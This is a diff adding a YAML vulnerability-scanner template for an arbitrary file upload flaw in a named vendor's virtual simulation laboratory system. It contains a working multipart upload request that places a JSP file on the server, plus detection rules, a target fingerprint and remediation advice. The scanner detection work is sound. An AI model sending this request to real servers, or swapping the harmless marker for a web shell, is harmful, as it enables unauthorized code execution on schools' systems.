@@ -1,0 +1,93 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0397
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /chatroom/FileUploadServlet
+    Headers: |-
+      Cookie: JSESSIONID=D608C8AF5AC63FB5DA57B858CFC42B42
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryGIc4ig8R
+    PostData: |-
+      ------WebKitFormBoundaryGIc4ig8R
+      Content-Disposition: form-data; name="aaa"; filename="1234.jsp"
+
+      <% out.println("testqqww"); %>
+      ------WebKitFormBoundaryGIc4ig8R--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 1234.jsp
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 虚拟仿真实验室系统FileUploadServlet存在任意文件上传漏洞
+    Description: |-
+      北京润尼尔科技股份有限公司（原北京润尼尔网络科技有限公司，以下简称“润尼尔或公司”）于2007年12月成立，实缴注册资本2483万，是一家在北京石景山区注册的国家高新技术企业、北京市专精特新企业，四届蝉联 “中国VR50强企业”。目前在武汉、西安、上海、成都、合肥、哈尔滨等地设立了分支机构。公司以虚拟仿真技术和网络技术为依托，面向各类学校提供集虚拟仿真教学资源、管理平台和虚拟现实设备为一体的“VR+教育”整体解决方案，旨在提高学生的实践动手能力，助力学校提高人才培养质量。北京润尼尔科技股份有限公司虚拟仿真实验室系统FileUploadServlet存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。
+
+      ![image-20240711190816566](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407111908243.png)
+      上传请求里带的文件名是 `1234.jsp`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：body="virexp/s"
+  en:
+    Name: Virtual Simulation Laboratory System FileUploadServlet Arbitrary File Upload
+    Description: |-
+      Beijing Runier Technology Co., Ltd. (formerly Beijing Runier Network Technology Co., Ltd., hereinafter referred to as "Runier" or "the Company") was founded in December 2007 with paid-in registered capital of RMB 24.83 million. It is a national high-tech enterprise and a Beijing "specialized, refined, distinctive, and innovative" enterprise registered in Shijingshan District, Beijing, and has been named one of the "China VR Top 50 Enterprises" for four consecutive terms. It has currently set up branches in Wuhan, Xi'an, Shanghai, Chengdu, Hefei, Harbin, and other locations. Relying on virtual simulation technology and network technology, the Company provides schools of all types with an integrated "VR + education" overall solution combining virtual simulation teaching resources, management platforms, and virtual reality equipment, aiming to improve students' hands-on practical ability and help schools improve the quality of talent cultivation. The FileUploadServlet of Beijing Runier Technology Co., Ltd.'s virtual simulation laboratory system has an arbitrary file upload vulnerability; attackers can obtain server privileges through this vulnerability.
+
+      ![image-20240711190816566](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407111908243.png)
+      The file name carried in the upload request is `1234.jsp`, **and** a success status is returned with the file name echoed in the response body → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that the file was "accepted", which **does not mean it is executable** — proving getshell would require accessing the uploaded path afterwards (a second step), and the corpus does not provide that path, so it was not generated; if the target echoes the request body as-is (a form echo page), false positives will occur; please review manually.
+    Solution: Upload endpoints must enforce authentication and perform dual validation of whitelisted file extensions + Content-Type; rename uploaded files (do not keep the user-supplied file name) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to PHP).
+    AffectedProducts: 'Fingerprint: body="virexp/s"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
